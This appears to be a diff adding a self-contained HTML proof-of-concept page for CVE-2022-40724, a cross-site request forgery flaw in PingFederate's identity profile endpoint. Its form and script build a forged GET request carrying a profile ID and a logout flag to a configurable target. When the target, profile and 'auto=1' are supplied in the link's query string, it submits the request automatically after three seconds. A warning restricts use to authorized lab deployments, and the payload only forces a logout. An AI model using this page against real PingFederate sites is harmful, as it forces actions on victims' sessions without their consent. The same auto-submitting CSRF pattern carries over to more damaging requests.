@@ -1,0 +1,202 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="referrer" content="no-referrer">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>CVE-2022-40724 static lab PoC</title>
+  <style>
+    body {
+      font-family: system-ui, sans-serif;
+      line-height: 1.5;
+      margin: 3rem auto;
+      max-width: 52rem;
+      padding: 0 1rem;
+    }
+
+    .warning {
+      border: 2px solid #a60;
+      padding: 1rem;
+    }
+
+    .field {
+      display: grid;
+      gap: 0.25rem;
+      margin: 1rem 0;
+    }
+
+    input,
+    button {
+      font: inherit;
+    }
+
+    input {
+      padding: 0.5rem;
+    }
+
+    button {
+      cursor: pointer;
+      padding: 0.5rem 0.75rem;
+    }
+
+    code {
+      overflow-wrap: anywhere;
+    }
+  </style>
+</head>
+<body>
+  <h1>CVE-2022-40724 static lab PoC</h1>
+
+  <div class="warning">
+    This page submits only a profile logout action for a synthetic authenticated
+    PingFederate session. It does not save fields, change passwords, send
+    verification email, or delete an account. Use only on an authorized,
+    disposable lab deployment.
+  </div>
+
+  <section id="configuration">
+    <h2>Configure the target</h2>
+    <form id="configuration-form">
+      <label class="field">
+        PingFederate base URL
+        <input
+          id="target-base"
+          name="target"
+          type="url"
+          autocomplete="off"
+          placeholder="https://pf.example.test:9031"
+          required
+        >
+      </label>
+      <label class="field">
+        LocalIdentityProfileID
+        <input
+          id="profile-id"
+          name="profile"
+          type="text"
+          autocomplete="off"
+          required
+        >
+      </label>
+      <button type="submit">Prepare logout request</button>
+    </form>
+  </section>
+
+  <section id="armed-request" hidden>
+    <h2>Prepared request</h2>
+    <p><code id="request-url"></code></p>
+    <form id="csrf-poc" method="GET" target="_top" action="">
+      <input
+        type="hidden"
+        id="profile-parameter"
+        name="LocalIdentityProfileID"
+        value=""
+      >
+      <input type="hidden" name="pf.logout" value="clicked">
+      <button id="submit-request" type="submit">Submit logout request</button>
+      <button id="cancel-request" type="button" hidden>Cancel automatic submit</button>
+    </form>
+    <p id="status">The prepared GET has not been submitted.</p>
+  </section>
+
+  <script>
+    (() => {
+      "use strict";
+
+      const configuration = document.getElementById("configuration");
+      const configurationForm = document.getElementById("configuration-form");
+      const targetBaseInput = document.getElementById("target-base");
+      const profileIdInput = document.getElementById("profile-id");
+      const armedRequest = document.getElementById("armed-request");
+      const csrfForm = document.getElementById("csrf-poc");
+      const profileParameter = document.getElementById("profile-parameter");
+      const requestUrl = document.getElementById("request-url");
+      const status = document.getElementById("status");
+      const cancelButton = document.getElementById("cancel-request");
+      const query = new URLSearchParams(window.location.search);
+      let automaticSubmissionTimer = null;
+
+      function profileEndpoint(value) {
+        const endpoint = new URL(value);
+        if (endpoint.protocol !== "http:" && endpoint.protocol !== "https:") {
+          throw new Error("Target base URL must use http or https.");
+        }
+        if (endpoint.username || endpoint.password) {
+          throw new Error("Target base URL must not contain credentials.");
+        }
+        if (endpoint.search || endpoint.hash) {
+          throw new Error("Target base URL must not contain a query or fragment.");
+        }
+
+        const basePath = endpoint.pathname.replace(/\/+$/, "");
+        endpoint.pathname = `${basePath}/pf/idprofile.ping`;
+        return endpoint;
+      }
+
+      function prepareRequest(autoSubmit) {
+        const baseUrl = targetBaseInput.value.trim();
+        const profileId = profileIdInput.value.trim();
+        if (!baseUrl || !profileId) {
+          status.textContent = "A base URL and LocalIdentityProfileID are required.";
+          return;
+        }
+
+        let endpoint;
+        try {
+          endpoint = profileEndpoint(baseUrl);
+        } catch (error) {
+          status.textContent = error.message;
+          armedRequest.hidden = true;
+          return;
+        }
+
+        csrfForm.action = endpoint.href;
+        profileParameter.value = profileId;
+
+        const exactRequest = new URL(endpoint.href);
+        exactRequest.search = new URLSearchParams([
+          ["LocalIdentityProfileID", profileId],
+          ["pf.logout", "clicked"]
+        ]).toString();
+        requestUrl.textContent = exactRequest.href;
+
+        configuration.hidden = true;
+        armedRequest.hidden = false;
+
+        if (autoSubmit) {
+          status.textContent = "Submitting the logout GET in three seconds.";
+          cancelButton.hidden = false;
+          automaticSubmissionTimer = window.setTimeout(() => {
+            csrfForm.submit();
+          }, 3000);
+        } else {
+          status.textContent = "Review the request, then submit it manually.";
+        }
+      }
+
+      configurationForm.addEventListener("submit", (event) => {
+        event.preventDefault();
+        prepareRequest(false);
+      });
+
+      cancelButton.addEventListener("click", () => {
+        if (automaticSubmissionTimer !== null) {
+          window.clearTimeout(automaticSubmissionTimer);
+          automaticSubmissionTimer = null;
+        }
+        cancelButton.hidden = true;
+        status.textContent = "Automatic submission canceled.";
+      });
+
+      const targetFromQuery = query.get("target");
+      const profileFromQuery = query.get("profile");
+      if (targetFromQuery && profileFromQuery) {
+        targetBaseInput.value = targetFromQuery;
+        profileIdInput.value = profileFromQuery;
+        prepareRequest(query.get("auto") === "1");
+      }
+    })();
+  </script>
+</body>
+</html>
+
